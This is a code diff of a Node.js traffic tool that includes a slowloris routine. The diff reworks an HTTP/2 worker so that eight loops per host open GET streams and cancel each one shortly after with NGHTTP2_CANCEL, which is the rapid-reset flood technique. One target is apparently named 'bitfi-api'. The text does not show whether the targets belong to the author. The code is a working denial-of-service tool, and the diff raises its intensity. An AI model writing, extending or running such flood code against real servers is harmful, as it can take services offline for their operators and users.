@@ -61,7 +61,7 @@ function slowloris(host, idx) {
 }
 
 function h2Worker(host) {
-  let session = null, closed = false, active = 0;
+  let session = null, closed = false;
   function connect() {
     if (stop || closed) return;
     try {
@@ -77,24 +77,25 @@ function h2Worker(host) {
     } catch { st.h2_errors++; if (!stop && !closed) setTimeout(connect, 500); }
   }
   connect();
-  (async () => {
+  for (let w = 0; w < 8; w++) (async () => {
     while (!stop && !closed) {
       if (!session || session.destroyed) { await new Promise((r) => setTimeout(r, 100)); continue; }
-      try {
-        const path = host.startsWith('bitfi-api') ? `/health?cb=${rnd()}` : `/?cb=${rnd()}`;
-        const stream = session.request({ ':method': 'GET', ':path': path, 'user-agent': UA, accept: '*/*' });
-        active++; st.h2_streams++;
-        const s0 = performance.now();
-        stream.on('response', (h) => {
-          const s = Number(h[':status'] || 0);
-          st.statuses[s] = (st.statuses[s] || 0) + 1;
-        });
-        stream.on('data', () => {});
-        stream.on('end', () => { active--; });
-        stream.on('error', () => { st.h2_errors++; active = Math.max(0, active - 1); });
-        stream.end();
-        if (Math.random() < 0.35) setTimeout(() => { try { if (!stream.closed && !stream.destroyed) { st.h2_resets++; stream.close(http2.constants.NGHTTP2_CANCEL); } } catch {} }, 50 + Math.random() * 250);
-      } catch { st.h2_errors++; await new Promise((r) => setTimeout(r, 50)); }
+      await new Promise((resolve) => {
+        try {
+          const path = host.startsWith('bitfi-api') ? `/health?cb=${rnd()}` : `/?cb=${rnd()}`;
+          const stream = session.request({ ':method': 'GET', ':path': path, 'user-agent': UA, accept: '*/*' });
+          st.h2_streams++;
+          let done = false;
+          const fin = () => { if (done) return; done = true; resolve(); };
+          stream.on('response', (h) => { const s = Number(h[':status'] || 0); st.statuses[s] = (st.statuses[s] || 0) + 1; });
+          stream.on('data', () => {});
+          stream.on('end', fin);
+          stream.on('close', fin);
+          stream.on('error', () => { st.h2_errors++; fin(); });
+          stream.end();
+          setTimeout(() => { try { if (!stream.destroyed) { st.h2_resets++; stream.close(http2.constants.NGHTTP2_CANCEL); } } catch {} fin(); }, 150 + Math.random() * 250);
+        } catch { st.h2_errors++; resolve(); }
+      });
     }
   })();
   return () => { closed = true; try { session?.close(); } catch {} };
@@ -111,7 +112,7 @@ async function warmWorker() {
       const req = https.get(url, { agent, headers: { 'user-agent': UA, accept: '*/*', 'cache-control': 'no-cache' } }, (res) => {
         st.warm_requests++;
         st.statuses[res.statusCode] = (st.statuses[res.statusCode] || 0) + 1;
-        res.once('data', () => { setTimeout(() => { res.resume(); res.on('end', () => { st.lat.push(Math.round(performance.now() - s0)); resolve(); }); }, 150); });
+        res.once('data', () => { setTimeout(() => { res.resume(); res.on('end', () => { st.lat.push(Math.round(performance.now() - s0)); if (st.lat.length > 4000) st.lat.splice(0, 1000); resolve(); }); }, 150); });
         res.on('error', () => { st.warm_errors++; resolve(); });
       });
       req.setTimeout(10000, () => { req.destroy(); st.warm_errors++; resolve(); });
